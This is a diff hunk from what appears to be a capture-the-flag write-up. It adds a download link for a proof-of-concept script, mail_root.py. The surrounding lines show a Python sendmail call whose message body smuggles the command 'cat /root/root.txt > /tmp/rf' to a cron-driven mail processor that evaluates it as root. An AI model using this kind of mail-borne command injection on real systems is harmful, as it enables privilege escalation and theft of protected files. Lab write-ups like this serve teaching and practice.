@@ -67,6 +67,8 @@ m.sendmail('james@localhost', 'root@localhost',
   'Subject: sysctl tuning\n\n[SYSCTL]\ncat /root/root.txt > /tmp/rf\n')"
 ```
 
+<strong>Download:</strong> [mail_root.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/phantom/mail_root.py)
+
 The cron interval is about a minute. When it fires, the processor reads the message, sees the marker, and evaluates the next line. Then it truncates the mailbox, so each delivery is one shot. We wait, then read the file.
 
 ```bash
